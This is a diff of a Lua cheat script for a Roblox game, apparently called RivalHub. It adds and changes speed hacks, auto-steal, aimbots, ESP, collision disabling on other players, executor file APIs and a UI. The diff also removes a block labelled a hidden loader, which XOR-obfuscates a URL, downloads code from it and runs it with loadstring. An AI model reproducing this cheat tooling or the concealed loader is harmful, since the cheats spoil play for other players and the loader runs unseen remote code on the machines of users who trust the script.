+        box(0.15, 0.58, 0.27, 0.27, 2, true)
+        box(0.58, 0.58, 0.27, 0.27, 2, false)
+    elseif name == "Settings" then
+        line(0.5, 0.13, 0.82, 0.3); line(0.82, 0.3, 0.82, 0.77)
+        line(0.82, 0.77, 0.18, 0.77); line(0.18, 0.77, 0.18, 0.3)
+        line(0.18, 0.3, 0.5, 0.13); line(0.18, 0.3, 0.82, 0.3)
+        line(0.5, 0.39, 0.5, 0.67); line(0.37, 0.54, 0.5, 0.67); line(0.63, 0.54, 0.5, 0.67)
+    elseif name == "Keybinds" then
+        box(0.08, 0.22, 0.84, 0.56, 3, false)
+        box(0.2, 0.37, 0.12, 0.12, 1, true)
+        box(0.44, 0.37, 0.12, 0.12, 1, true)
+        box(0.68, 0.37, 0.12, 0.12, 1, true)
+        line(0.29, 0.64, 0.71, 0.64)
+    end
+    return root
+end
+function MVPUI.colorSectionIcon(root, color)
+    if not root then return end
+    for _, object in ipairs(root:GetDescendants()) do
+        if object:IsA("Frame") and object.Name == "IconInk" then object.BackgroundColor3 = color end
+        if object:IsA("UIStroke") then object.Color = color end
+    end
+end
+
+function MVPUI.fit()
+    if not mainUIScale or not main or not main.Parent then return end
+    local cam = Workspace.CurrentCamera
+    if not cam then return end
+    local viewport = cam.ViewportSize
+    local width = 315
+    local height = 368
+    local scale = math.max(0.25, math.min(uiScaleValue / 100, (viewport.X - 24) / width, (viewport.Y - 24) / height))
+    mainUIScale.Scale = scale
+    MVPUI.width, MVPUI.height = width, height
+    main.Size = UDim2.fromOffset(width, height)
+    local size = Vector2.new(width * mainUIScale.Scale, height * mainUIScale.Scale)
+    local point = main.AbsolutePosition
+    main.Position = UDim2.fromOffset(_clamp(point.X, 8, math.max(8, viewport.X - size.X - 8)),
+        _clamp(point.Y, 8, math.max(8, viewport.Y - size.Y - 8)))
+    if pbFrame and pbFrame.Parent and MVPUI.hudScale then
+        local compact = viewport.X < 600 or viewport.X < viewport.Y * 1.18
+        local right = main.Position.X.Offset + size.X + 14
+        local room = viewport.X - right - 12
+        local hudScale = compact and math.min(1, (viewport.X - 24) / 280) or math.clamp(room / 280, 0.7, 1)
+        MVPUI.hudScale.Scale = hudScale
+        local hudWidth, hudHeight = 280 * hudScale, 52 * hudScale
+        if not savedProgressBarPos then
+            if compact then
+                pbFrame.Position = UDim2.fromOffset((viewport.X - hudWidth) / 2,
+                    math.min(viewport.Y - hudHeight - 12, main.Position.Y.Offset + size.Y + 14))
+            else
+                pbFrame.Position = UDim2.fromOffset(viewport.X - hudWidth - 12, 16)
+            end
+        else
+            local sx = tonumber(savedProgressBarPos.XScale) or 0
+            local ox = tonumber(savedProgressBarPos.XOffset) or 16
+            local sy = tonumber(savedProgressBarPos.YScale) or 0
+            local oy = tonumber(savedProgressBarPos.YOffset) or 16
+            local absX = sx * viewport.X + ox
+            local absY = sy * viewport.Y + oy
+            absX = math.clamp(absX, 6, math.max(6, viewport.X - hudWidth - 6))
+            absY = math.clamp(absY, 6, math.max(6, viewport.Y - hudHeight - 6))
+            pbFrame.Position = UDim2.fromOffset(absX, absY)
+        end
+    end
+
+end
+function MVPUI.effectsLoop(root)
+    local state = MVPUI
+    if state.effectConn then state.effectConn:Disconnect() end
+    local accumulator, elapsed = 0, 0
+    local connection
+    connection = RunService.Heartbeat:Connect(function(dt)
+        if not root.Parent or _mySession ~= _G.RivalHubSession then
+            connection:Disconnect()
+            if state.effectConn == connection then state.effectConn = nil end
+            return
+        end
+        accumulator = accumulator + dt
+        elapsed = elapsed + dt
+        if accumulator < 1 / 24 then return end
+        accumulator = 0
+        local panel = root:FindFirstChild("Main")
+        if not state.effects or not panel or not panel.Visible then return end
+        for i, item in ipairs(state.animated) do
+            if item.object.Parent then
+                item.object.Position = item.position + UDim2.fromOffset(math.sin(elapsed * 0.6 + i) * (item.x or 0),
+                    math.sin(elapsed * 1.1 + i) * (item.y or 4))
+                if item.rotate then item.object.Rotation = math.sin(elapsed * 0.7 + i) * item.rotate end
+            end
+        end
+        if state.titleGradient and state.titleGradient.Parent then
+            state.titleGradient.Offset = Vector2.new(math.sin(elapsed * 0.45) * 0.28, 0)
+        end
+    end)
+    state.effectConn = connection
+    root.Destroying:Connect(function()
+        connection:Disconnect()
+        if state.effectConn == connection then state.effectConn = nil end
+        for _, tween in pairs(state.tweens) do pcall(function() tween:Cancel() end) end
+        if state.backgroundTween then pcall(function() state.backgroundTween:Cancel() end) end
+        state.animated, state.cards, state.tweens = {}, {}, {}
+    end)
+end
+
+function paintFloatingBtn(button, active)
+    if not button or not button.Parent then return end
+    local color = Color3.fromRGB(90, 190, 255)
+    button.BackgroundColor3 = active and Color3.fromRGB(18, 70, 160) or Color3.fromRGB(10, 26, 54)
+    local gradient = button:FindFirstChild("BtnGrad")
+    if gradient then gradient.Color = active and ColorSequence.new(Color3.fromRGB(50, 160, 255), Color3.fromRGB(18, 70, 170))
+        or ColorSequence.new(Color3.fromRGB(24, 70, 140), Color3.fromRGB(8, 22, 48)) end
+    local stroke = button:FindFirstChildOfClass("UIStroke")
+    if stroke then stroke.Color = active and Color3.fromRGB(120, 210, 255) or Color3.fromRGB(55, 130, 230)
+        stroke.Thickness = active and 2.4 or 1.5; stroke.Transparency = active and 0.0 or 0.22 end
+    local label = button:FindFirstChild("TextLabel")
+    if label then
+        label.TextColor3 = Color3.fromRGB(235, 248, 255)
+        label.Font = Enum.Font.GothamBlack
+    end
+    local status = button:FindFirstChild("Status")
+    if status then status.Text = active and "ON" or "OFF"
+        status.TextColor3 = active and Color3.fromRGB(140, 230, 255) or Color3.fromRGB(110, 160, 220)
+        status.Font = Enum.Font.GothamBold end
+    local dot = button:FindFirstChild("StatusDot")
+    if dot then
+        dot.BackgroundColor3 = active and Color3.fromRGB(90, 220, 255) or Color3.fromRGB(50, 120, 200)
+        if dot:IsA("TextLabel") then dot.TextColor3 = active and Color3.fromRGB(90, 220, 255) or Color3.fromRGB(50, 120, 200) end
+    end
+    local edge = button:FindFirstChild("AccentEdge")
+    if edge then edge.BackgroundColor3 = color; edge.BackgroundTransparency = active and 1 or 0.35 end
 end
 
 function applyFloatingButtonScale()
     for _, uiScale in ipairs(_floatingUIScales) do
         if uiScale and uiScale.Parent then
             uiScale.Scale = floatingButtonScale
-        end
-    end
-    if MobilePanel and getDefaultButtonPosition then
-        for _, btn in ipairs(MobilePanel:GetChildren()) do
-            if btn:IsA("TextButton") and not savedButtonPositions[btn.Name] then
-                local x, y = getDefaultButtonPosition(btn.Name)
-                btn.Position = UDim2.new(0, x, 0, y)
+            local button = uiScale.Parent
+            if button:IsA("GuiObject") and Workspace.CurrentCamera then
+                local viewport = Workspace.CurrentCamera.ViewportSize
+                local width = 108 * floatingButtonScale
+                local height = 32 * floatingButtonScale
+                button.Position = UDim2.fromOffset(_clamp(button.Position.X.Offset, 6, math.max(6, viewport.X - width - 6)),
+                    _clamp(button.Position.Y.Offset, 6, math.max(6, viewport.Y - height - 6)))
             end
         end
     end
 end
 
-local function drag(f, dragZoneHeight, ignoreLock)
+local function drag(f, dragZoneHeight)
     local dn, ds, sp, di = false, nil, nil, nil
     local endConn = nil
-    local mover = newSmoothMover(f)
     local zone = dragZoneHeight or 99999
-    local baseHeight = f.Size.Y.Offset
     local function stopDrag()
         local wasDragging = dn
         dn = false
@@ -4936,192 +6841,159 @@ local function drag(f, dragZoneHeight, ignoreLock)
             endConn:Disconnect()
             endConn = nil
         end
-        mover.stop()
-        if wasDragging then task.defer(saveAllSettings) end
+        if wasDragging then
+            if f == pbFrame or (f and f.Name == "RivalHubAutoStealHud") then
+                savedProgressBarPos = {
+                    XScale = f.Position.X.Scale,
+                    XOffset = f.Position.X.Offset,
+                    YScale = f.Position.Y.Scale,
+                    YOffset = f.Position.Y.Offset,
+                }
+            end
+            task.defer(function() pcall(saveAllSettings, true) end)
+        end
     end
-    hubConnect(f.InputBegan, function(i)
-        if uiLocked and not ignoreLock then return end
+    f.InputBegan:Connect(function(i)
+        if uiLocked then return end
         if _isDraggingButton then return end
         if i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch then
             local framePos = f.AbsolutePosition
-            local ratio = baseHeight > 0 and f.AbsoluteSize.Y / baseHeight or 1
-            if i.Position.Y > framePos.Y + zone * ratio then return end
+            if i.Position.Y > framePos.Y + zone then return end
             dn = true; ds = i.Position; sp = f.Position
             if endConn then endConn:Disconnect() end
-            endConn = hubConnect(i.Changed, function()
+            endConn = i.Changed:Connect(function()
                 if i.UserInputState == Enum.UserInputState.End then stopDrag() end
             end)
         end
     end)
-    hubConnect(f.InputEnded, function(i)
+    f.InputEnded:Connect(function(i)
         if i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch then
             stopDrag()
         end
     end)
-    hubConnect(UIS.InputEnded, function(i)
+    UIS.InputEnded:Connect(function(i)
         if i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch then
             stopDrag()
         end
     end)
-    hubConnect(f.InputChanged, function(i)
+    f.InputChanged:Connect(function(i)
         if i.UserInputType == Enum.UserInputType.MouseMovement or i.UserInputType == Enum.UserInputType.Touch then di = i end
     end)
-    hubConnect(UIS.InputChanged, function(i)
+    UIS.InputChanged:Connect(function(i)
         if i == di and dn then
-            if uiLocked and not ignoreLock then stopDrag(); return end
+            if uiLocked then stopDrag(); return end
             if _isDraggingButton then return end
             if not ds or not sp then return end
             local nX = sp.X.Offset + (i.Position.X - ds.X)
             local nY = sp.Y.Offset + (i.Position.Y - ds.Y)
-            mover.move(sp.X.Scale, nX, sp.Y.Scale, nY)
+            f.Position = UDim2.new(sp.X.Scale, nX, sp.Y.Scale, nY)
         end
     end)
 end
 
-local _speedEngine = { started = false, conn = nil, signal = nil }
+_G.__RivalHubSpeedEngine = _G.__RivalHubSpeedEngine or {}
 do
-    local _ok, _sig = pcall(function() return RunService.PreSimulation end)
-    _speedEngine.signal = (_ok and _sig) or RunService.Heartbeat
-end
-
-local function _spd_isRagdollState(hum)
-    if not hum then return true end
-    local st = hum:GetState()
-    return hum.PlatformStand or st == Enum.HumanoidStateType.Physics
-        or st == Enum.HumanoidStateType.Ragdoll or st == Enum.HumanoidStateType.FallingDown
-end
-
-local function _spd_getTargetSpeed()
-    if laggerCarryToggled then return LAGGER_CARRY_SPEED end
-    if laggerToggled then return LAGGER_SPEED end
-    if speedMode then return CS end
-    return NS
-end
-
-local function _spd_resetMovement()
-    HIJACK.release()
-    HIJACK.lastStep = nil
-    lastMoveDir = _V3zero
-    _easedSpeed = nil
-    _orsEngineSpeed = 0
-    HIJACK.v = _V3new(0, HIJACK.v.Y or 0, 0)
-end
-
-local function _spd_step()
-    local character = LP.Character
-    local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-    local root = character and character:FindFirstChild("HumanoidRootPart")
-    if not humanoid or not root or humanoid.Health <= 0 then _orsEngineSpeed = 0; HIJACK.release(); return end
-    if autoBatEnabled or autoLeftEnabled or autoRightEnabled or dropActive then
-        _spd_resetMovement()
-        return
+    local function blocked(hum)
+        return not hum or hum.Health <= 0 or _isRagdollState(hum) or autoBatEnabled
+            or autoLeftEnabled or autoRightEnabled or dropActive or _G.IsDropping
+            or TPBatState.enabled or (_G.__RivalHubIsBatV2 and _G.__RivalHubIsBatV2())
     end
-    if _spd_isRagdollState(humanoid) then
-        _spd_resetMovement()
-        return
-    end
-    local move = humanoid.MoveDirection
-    local selectedSpeed = math.clamp(tonumber(_spd_getTargetSpeed()) or 0, 0, 10000)
-    if move.Magnitude > 0.05 and selectedSpeed > 0 then
-        _applyVelocitySpeed(move, selectedSpeed, root)
-    else
-        lastMoveDir = _V3zero
-        _applyVelocitySpeed(nil, 1, root)
-    end
-end
-
-local function _spd_stop()
-    if _speedEngine.conn then
-        _speedEngine.conn:Disconnect()
-        _speedEngine.conn = nil
-    end
-    _spd_resetMovement()
-end
-
-local function _spd_start()
-    _spd_stop()
-    _speedEngine.started = true
-    _speedEngine.conn = hubConnect(_speedEngine.signal, _spd_step)
-end
-
-local function _spd_applyNow()
-    local character = LP.Character
-    local hum = character and character:FindFirstChildOfClass("Humanoid")
-    local root = character and character:FindFirstChild("HumanoidRootPart")
-    if not hum or not root or hum.Health <= 0 or _spd_isRagdollState(hum) then return end
-    local direction = hum.MoveDirection.Magnitude > 0.05 and hum.MoveDirection or nil
-    _applyVelocitySpeed(direction, _spd_getTargetSpeed(), root)
-end
-
-applySpeedNow = _spd_applyNow
-
-_spd_start()
-
-hubConnect(LP.CharacterAdded, function()
-    task.wait(0.5)
-    _spd_resetMovement()
-    _spd_start()
-end)
-hubConnect(LP.CharacterRemoving, function()
-    _spd_stop()
-end)
-
-local enemyPartLists = setmetatable({}, {__mode = "k"})
-
-local function trackEnemyParts(character)
-    local list = enemyPartLists[character]
-    if list then return list end
-    list = {}
-    enemyPartLists[character] = list
-    local function add(instance)
-        if instance:IsA("BasePart") then
-            list[#list + 1] = instance
-            if instance.CanCollide then instance.CanCollide = false end
-        end
-    end
-    for _, instance in ipairs(character:GetDescendants()) do add(instance) end
-    hubConnect(character.DescendantAdded, add)
-    return list
-end
-
-local function disableEnemyCollisions()
-    for _, plr in ipairs(_GetPlayersCached()) do
-        if plr ~= LP and plr.Character then
-            local list = trackEnemyParts(plr.Character)
-            local index = 1
-            while index <= #list do
-                local part = list[index]
-                if part.Parent then
-                    if part.CanCollide then part.CanCollide = false end
-                    index = index + 1
-                else
-                    table.remove(list, index)
+    local function applyNow()
+        local char = LP.Character
+        local hum = char and char:FindFirstChildOfClass("Humanoid")
+        local root = char and char:FindFirstChild("HumanoidRootPart")
+        if not root or blocked(hum) then lastMoveDir = _V3zero; return end
+        if useVenixCarryEngine then return end
+        if _s2VelState.root ~= root then _hookVelHRP(_setupVelChecked(char)) end
+        local direction = hum.MoveDirection
+        if direction.Magnitude > 0 then lastMoveDir = direction
+        else
+            direction = nil
+            if lastMoveDir.Magnitude > 0 then
+                for key in pairs(MOVE_KEYS) do
+                    if UIS:IsKeyDown(key) then direction = lastMoveDir; break end
                 end
             end
         end
+        _applyVelocitySpeed(direction, getActiveMoveSpeed(), root)
     end
+    local function stop()
+        if _G.__RivalHubSpeedEngine.conn then _G.__RivalHubSpeedEngine.conn:Disconnect(); _G.__RivalHubSpeedEngine.conn = nil end
+        MVPVenixCarry:stop()
+        lastMoveDir = _V3zero
+    end
+    local function start()
+        stop()
+        if useVenixCarryEngine then MVPVenixCarry:start() end
+        _G.__RivalHubSpeedEngine.conn = RunService.RenderStepped:Connect(function()
+            if _mySession ~= _G.RivalHubSession then stop(); return end
+            applyNow()
+        end)
+    end
+    _G.__RivalHubRefreshSpeedEngine = start
+    _G.__RivalHubStopSpeedEngine = stop
+    _G.__RivalHubApplySpeedNow = applyNow
+    pcall(start)
+    LP.CharacterRemoving:Connect(function() stop(); _s2VelState.root = nil end)
+    LP.CharacterAdded:Connect(function(char)
+        task.wait(0.5)
+        if _mySession ~= _G.RivalHubSession then return end
+        _hookVelHRP(_setupVelChecked(char))
+        start()
+    end)
 end
 
-local _ragdollStealConn = nil
 function setupMovementAndIndicators(char)
     if steppedConn then steppedConn:Disconnect(); steppedConn = nil end
     if movementLoop then movementLoop:Disconnect(); movementLoop = nil end
 
-    if _ragdollStealConn then _ragdollStealConn:Disconnect(); _ragdollStealConn = nil end
-    local humForRagdoll = char:WaitForChild("Humanoid", 5)
-    if humForRagdoll then
-        _ragdollStealConn = hubConnect(humForRagdoll.StateChanged, function(_, new)
-            if new == Enum.HumanoidStateType.Ragdoll and resetAutoStealState then
-                pcall(resetAutoStealState)
-                if updateProgressBarVisibility then updateProgressBarVisibility() end
+    local ccAcc = 0
+    steppedConn = RunService.Heartbeat:Connect(function(dt)
+        ccAcc = ccAcc + dt
+        if ccAcc < 0.05 then return end
+        ccAcc = 0
+        local plist = _GetPlayersCached()
+        for i = 1, #plist do
+            local p = plist[i]
+            if p ~= LP then
+                local ch = p.Character
+                if ch then
+                    local parts = ch:GetChildren()
+                    for j = 1, #parts do
+                        local part = parts[j]
+                        if part:IsA("BasePart") and part.CanCollide then
+                            part.CanCollide = false
+                        end
+                    end
+                end
             end
-        end)
-    end
+        end
+    end)
 
-    steppedConn = hubConnect(_speedEngine.signal, disableEnemyCollisions)
-
-    local lastDisplayedSpeed = nil
-    movementLoop = hubConnect(RunService.RenderStepped, function()
+    local frameCount, lastStats, statAccumulator = 0, _tick(), 0
+    movementLoop = RunService.RenderStepped:Connect(function(dt)
+        frameCount = frameCount + 1
+        statAccumulator = statAccumulator + dt
+        if statAccumulator >= 0.5 then
+            local now = _tick()
+            local fps = _floor(frameCount / math.max(now - lastStats, 0.01) + 0.5)
+            frameCount, statAccumulator, lastStats = 0, 0, now
+            local ping
+            pcall(function() ping = game:GetService("Stats").Network.ServerStatsItem["Data Ping"]:GetValue() end)
+            if type(ping) ~= "number" then pcall(function() ping = LP:GetNetworkPing() * 1000 end) end
+            local pingText = type(ping) == "number" and tostring(_floor(ping + 0.5)) or "--"
+            stealHud.statsText = tostring(fps) .. " FPS  ·  PING: " .. pingText .. " MS"
+            if stealHud.fpsLabel and stealHud.fpsLabel.Parent then
+                stealHud.fpsLabel.Text = tostring(fps) .. " FPS"
+            elseif stealHud.stats and stealHud.stats.Parent then
+                stealHud.stats.Text = tostring(fps) .. " FPS"
+            end
+            if stealHud.pingLabel and stealHud.pingLabel.Parent then
+                stealHud.pingLabel.Text = pingText .. " MS"
+            end
+            if stealHud.mode and stealHud.mode.Parent then stealHud.mode.Text = autoStealMode end
+            if MVPUI.footerStats and MVPUI.footerStats.Parent then MVPUI.footerStats.Text = stealHud.statsText end
+        end
         local char2 = LP.Character
         if not char2 then return end
         local hum = char2:FindFirstChildOfClass("Humanoid")
@@ -5137,12 +7009,9 @@ function setupMovementAndIndicators(char)
                 end
             end
         end
-        if speedLabel then
-            local shown = _floor((_orsEngineSpeed or 0) * 10 + 0.5)
-            if shown ~= lastDisplayedSpeed then
-                lastDisplayedSpeed = shown
-                speedLabel.Text = string.format("Speed : %.1f", shown / 10)
-            end
+        if speedLabel and speedLabel.Parent then
+            local displaySpeed = getActiveMoveSpeed()
+            speedLabel.Text = string.format("VELOCIDAD: %.1f", displaySpeed)
         end
     end)
     setupSpeedIndicator(char)
@@ -5151,42 +7020,11 @@ end
 
 function toggleLockUI(state)
     if state == nil then uiLocked = not uiLocked else uiLocked = state end
+    mobileButtonsLocked = uiLocked
     if setLockUIVisual then setLockUIVisual(uiLocked) end
+    if MVPUI.lockButtonsSetter then pcall(MVPUI.lockButtonsSetter, mobileButtonsLocked) end
 end
--- Hidden anti lag/smooth graphics loader (URL obfuscated)
-task.spawn(function()
-    local function _xorDecode(s)
-        local t = {}
-        for i = 1, #s do
-            local b = string.byte(s, i)
-            local x
-            if bit32 and type(bit32.bxor) == "function" then
-                x = bit32.bxor(b, 23)
-            else
-                local r, bit, a, c = 0, 1, b, 23
-                while a > 0 or c > 0 do
-                    local ab, cb = a % 2, c % 2
-                    if ab ~= cb then r = r + bit end
-                    a = math.floor(a / 2)
-                    c = math.floor(c / 2)
-                    bit = bit * 2
-                end
-                x = r
-            end
-            t[i] = string.char(x)
-        end
-        return table.concat(t)
-    end
-    local ok, src = pcall(function()
-        return game:HttpGet(_xorDecode("\127ccgd-88gvdcru~y9txz8ev`8%_\"]nF\\R"))
-    end)
-    if ok and type(src) == "string" and #src > 50 then
-        local fn = loadstring(src)
-        if type(fn) == "function" then
-            pcall(fn)
-        end
-    end
-end)
+
 function disableAllAimbots()
     if autoBatEnabled then
         disableAutoBat()
@@ -5195,18 +7033,129 @@ function disableAllAimbots()
     end
 end
 
-local _saveQueued = false
-local function resolveORSFileApi()
-    local readFn = type(readfile) == "function" and readfile or nil
-    local writeFn = type(writefile) == "function" and writefile or nil
-    return readFn, writeFn
+function stopAllBackgroundTasks()
+    if movementLoop then movementLoop:Disconnect(); movementLoop = nil end
+    if steppedConn then steppedConn:Disconnect(); steppedConn = nil end
+    stopEnemySpeed()
+    if stretchEnabled then disableStretch() end
+    if stretchConn then stretchConn:Disconnect(); stretchConn = nil end
+    if stretchFovConn then stretchFovConn:Disconnect(); stretchFovConn = nil end
+    if AntiRagdollV1.isRunning() then AntiRagdollV1.stop() end
+    if AntiRagdollV2.Enabled then stopAntiRagdollV2() end
+    if antiDieEnabled then AntiDieModule.stop() end
+    if antiBatEnabled then stopAntiBat() end
+    if antiFlingEnabled then stopAntiFling() end
+    stopBatCounter()
+    if stopBatCounterV2 then stopBatCounterV2() end
+    stopMedusaCounter()
+    stopAutoSteal()
+    disableAutoBat()
+    stopAutoLeft()
+    stopAutoRight()
+    if _G.__RivalHubStopBatV2 then pcall(_G.__RivalHubStopBatV2) end
+    if TPBatState and TPBatState.enabled and tpBatSetEnabled then pcall(tpBatSetEnabled, false) end
+    if unwalkEnabled then stopUnwalk() end
+    if antiLagEnabled then disableAntiLag() end
+    if espEnabled then toggleESP(false) end
+    if espLineEnabled then stopESPLine() end
+    if dropActive then stopDropBrainrot() end
+    if bodyLockEnabled then stopBodyLock() end
+    _blSuppressCount = 0
+    _blWasEnabled = false
+    if _blRestoreTimer then pcall(task.cancel, _blRestoreTimer); _blRestoreTimer = nil end
+    if _bodyLockConn then _bodyLockConn:Disconnect(); _bodyLockConn = nil end
+    for _, t in ipairs(dropConnections) do
+        if type(t) == "thread" then pcall(task.cancel, t)
+        elseif type(t) == "RBXScriptConnection" then pcall(t.Disconnect, t) end
+    end
+    dropConnections = {}
+    dropActive = false
+    alPhase = 1
+    arPhase = 1
+    lastDropTime = 0
+    medusaDebounce = false
+    medusaLastUsed = 0
+    if _G.__RivalHubStopSpeedEngine then pcall(_G.__RivalHubStopSpeedEngine) end
 end
 
-local function orsFileExists(path)
-    local readFn = resolveORSFileApi()
+local _rivalHubSaveState = {
+    lastAt = 0,
+    queued = false,
+    writing = false,
+    dirty = false,
+    revision = 0,
+    retryCount = 0,
+}
+local function resolveRivalHubFileApi()
+    local env = (type(getgenv) == "function" and getgenv()) or _G
+    local synApi = rawget(env, "syn") or rawget(_G, "syn")
+    local flux = rawget(env, "fluxus") or rawget(_G, "fluxus")
+    local readCandidates = {
+        rawget(env, "readfile"),
+        synApi and synApi.readfile,
+        flux and flux.readfile,
+        rawget(_G, "readfile"),
+    }
+    local writeCandidates = {
+        rawget(env, "writefile"),
+        synApi and synApi.writefile,
+        flux and flux.writefile,
+        rawget(_G, "writefile"),
+    }
+    local isfileCandidates = {
+        rawget(env, "isfile"),
+        synApi and synApi.isfile,
+        flux and flux.isfile,
+        rawget(_G, "isfile"),
+    }
+    local readFn, writeFn, isFileFn
+    for _, fn in ipairs(readCandidates) do if type(fn) == "function" then readFn = fn; break end end
+    for _, fn in ipairs(writeCandidates) do if type(fn) == "function" then writeFn = fn; break end end
+    for _, fn in ipairs(isfileCandidates) do if type(fn) == "function" then isFileFn = fn; break end end
+    return readFn, writeFn, isFileFn
+end
+
+local function rivalHubConfigPaths()
+    local uid = tostring(LP and LP.UserId or "0")
+    return {
+        "NineDuels_" .. uid .. ".json",
+        "NineDuels.json",
+        "MVP_" .. uid .. ".json",
+        "MVP.json",
+    }
+end
+
+local function rivalHubFileExists(path)
+    local readFn, _, isFileFn = resolveRivalHubFileApi()
+    if isFileFn then
+        local ok, exists = pcall(isFileFn, path)
+        if ok and exists == true then return true end
+    end
     if not readFn then return false end
     local ok, data = pcall(readFn, path)
-    return ok and type(data) == "string"
+    return ok and type(data) == "string" and #data > 2
+end
+
+local function rivalHubReadConfig()
+    local readFn = resolveRivalHubFileApi()
+    if not readFn then return nil, "no readfile" end
+    -- Prefer current CONFIG_FILE, then fallbacks
+    local paths = {CONFIG_FILE}
+    for _, path in ipairs(rivalHubConfigPaths()) do
+        if path ~= CONFIG_FILE then paths[#paths + 1] = path end
+    end
+    for _, path in ipairs(paths) do
+        if rivalHubFileExists(path) then
+            local ok, data = pcall(readFn, path)
+            if ok and type(data) == "string" and #data > 2 then
+                local decOk, decoded = pcall(function() return HS:JSONDecode(data) end)
+                if decOk and type(decoded) == "table" then
+                    return decoded, path, data
+                end
+            end
+        end
+    end
+    return nil, "not found"
 end
 
 function buildConfigTable()
@@ -5214,42 +7163,61 @@ function buildConfigTable()
         normalSpeed = NS, carrySpeed = CS,
         laggerSpeed1 = LAGGER_SPEED, laggerSpeed2 = LAGGER_CARRY_SPEED,
         stealRadius = CONFIG.STEAL_RANGE,
-        autoStealEnabled = CONFIG.AUTO_STEAL_ENABLED == true,
+        holdMin = CONFIG.HOLD_MIN, holdMax = CONFIG.HOLD_MAX, entryDelay = CONFIG.ENTRY_DELAY, cooldown = CONFIG.COOLDOWN, primeRange = CONFIG.PRIME_RANGE,
         antiRagdollMode = antiRagdollMode, antiDieEnabled = antiDieEnabled,
-        medusaCounterEnabled = medusaCounterEnabled, batCounterEnabled = batCounterEnabled,
-        infJumpEnabled = infJumpEnabled, autoSwingEnabled = autoSwingEnabled,
-        laggerToggled = laggerToggled, laggerCarryToggled = laggerCarryToggled, speedMode = speedMode,
-        autoBatEnabled = autoBatEnabled, autoLeftEnabled = autoLeftEnabled, autoRightEnabled = autoRightEnabled,
-        bodyLockEnabled = bodyLockEnabled, bodyLockRange = bodyLockRange,
-        unwalkEnabled = unwalkEnabled, dropMode = dropMode, animPack = currentAnimPack,
-        aimbotSpeed = AIMBOT_SPEED,
-        fovEnabled = fovEnabled, shinyModeEnabled = shinyModeEnabled,
-        uiScale = uiScaleValue,
-        autoStealScale = autoStealScaleValue,
+        antiBat = antiBatEnabled,
+        antiFling = antiFlingEnabled,
+        autoSteal = CONFIG.AUTO_STEAL_ENABLED,
+        autoBat = autoBatEnabled, autoLeft = autoLeftEnabled, autoRight = autoRightEnabled,
+        medusaCounter = medusaCounterEnabled, batCounter = batCounterEnabled,
+        batCounterV2 = batCounterV2Enabled, unwalkEnabled = unwalkEnabled,
+        laggerToggled = laggerToggled, laggerCarryToggled = laggerCarryToggled,
+        carryMode = speedMode, batAimbotSpeed = BAT_AIMBOT_SPEED,
+        dropMode = dropMode, stretchEnabled = stretchEnabled, stretchFOV = stretchFOV,
+        uiScale = uiScaleValue, animPack = currentAnimPack,
         espEnabled = espEnabled,
-        espBoxEnabled = espBoxEnabled,
         espLineEnabled = espLineEnabled,
+        vividGraphics = vividGraphicsEnabled,
         hideButtons = hideButtonsEnabled,
-        antiLag = antiLagEnabled, potatoGraphics = potatoGraphicsEnabled, skyTheme = skyTheme, mobileButtonPositions = savedButtonPositions,
+        antiLag = antiLagEnabled,
+        skyTheme = skyTheme, mobileButtonPositions = savedButtonPositions,
         dropBrainrotKey = {kb = KB.DropBrainrot.kb and KB.DropBrainrot.kb.Name, gp = KB.DropBrainrot.gp and KB.DropBrainrot.gp.Name},
         autoLeftKey = {kb = KB.AutoLeft.kb and KB.AutoLeft.kb.Name, gp = KB.AutoLeft.gp and KB.AutoLeft.gp.Name},
         autoRightKey = {kb = KB.AutoRight.kb and KB.AutoRight.kb.Name, gp = KB.AutoRight.gp and KB.AutoRight.gp.Name},
         autoBatKey = {kb = KB.AutoBat.kb and KB.AutoBat.kb.Name, gp = KB.AutoBat.gp and KB.AutoBat.gp.Name},
         tpFloorKey = {kb = KB.TPFloor.kb and KB.TPFloor.kb.Name, gp = KB.TPFloor.gp and KB.TPFloor.gp.Name},
+        instantResetKey = {kb = KB.InstantReset.kb and KB.InstantReset.kb.Name, gp = KB.InstantReset.gp and KB.InstantReset.gp.Name},
+        guiHideKey = {kb = KB.GuiHide.kb and KB.GuiHide.kb.Name, gp = KB.GuiHide.gp and KB.GuiHide.gp.Name},
         carryToggleKey = {kb = KB.CarryToggle.kb and KB.CarryToggle.kb.Name, gp = KB.CarryToggle.gp and KB.CarryToggle.gp.Name},
         laggerModeKey = {kb = KB.LaggerMode.kb and KB.LaggerMode.kb.Name, gp = KB.LaggerMode.gp and KB.LaggerMode.gp.Name},
-        instaResetKey = {kb = KB.InstaReset.kb and KB.InstaReset.kb.Name, gp = KB.InstaReset.gp and KB.InstaReset.gp.Name},
-        instaResetPos = instaResetFloatingPos,
+        batV2Key = {kb = KB.BatV2.kb and KB.BatV2.kb.Name, gp = KB.BatV2.gp and KB.BatV2.gp.Name},
+        floatKey = {kb = KB.Float.kb and KB.Float.kb.Name, gp = KB.Float.gp and KB.Float.gp.Name},
+        floatEnabled = _G.__RivalHubFloatIsRunning and _G.__RivalHubFloatIsRunning() or false,
+        bodyLockEnabled = bodyLockEnabled, bodyLockRange = bodyLockRange,
         progressBarPos = savedProgressBarPos, lockUI = uiLocked,
-        floatingButtonScale = floatingButtonScale,
-        orsBackgroundIndex = orsBackgroundIndex,
-        orsBackgroundButtons = orsBackgroundButtons,
-        orsMobileButtonsEnabled = orsMobileButtonsEnabled,
-        orsButtonType = orsButtonType,
-        bodyType = bodyTypeValue, cosmetic = cosmeticValue, outfitIndex = currentOutfitIndex, themeColor = currentColorTheme,
+        backgroundIndex = backgroundIndex,
+        backgroundImageTransparency = backgroundImageTransparency,
+        backgroundMode = backgroundMode, floatingButtonScale = floatingButtonScale,
+        outfitIndex = currentOutfitIndex, vx7AvatarIndex = VX7A.index, themeColor = currentColorTheme,
+        rivalTitleTheme = currentRivalTitleTheme,
+        infiniteJumpEnabled = InfiniteJump.enabled == true,
+        infiniteJumpMode = InfiniteJump.mode == "manual" and "manual" or "hold",
+        autoStealMode = autoStealMode,
+        autoTpDown = autoTpDownEnabled,
+        autoTpHeight = autoTpHeight,
+        useVenixCarryEngine = useVenixCarryEngine,
+        softCarry = MVPVenixCarry.softStealEnabled,
+        softCarrySpeed = MVPVenixCarry.softStealSpeed,
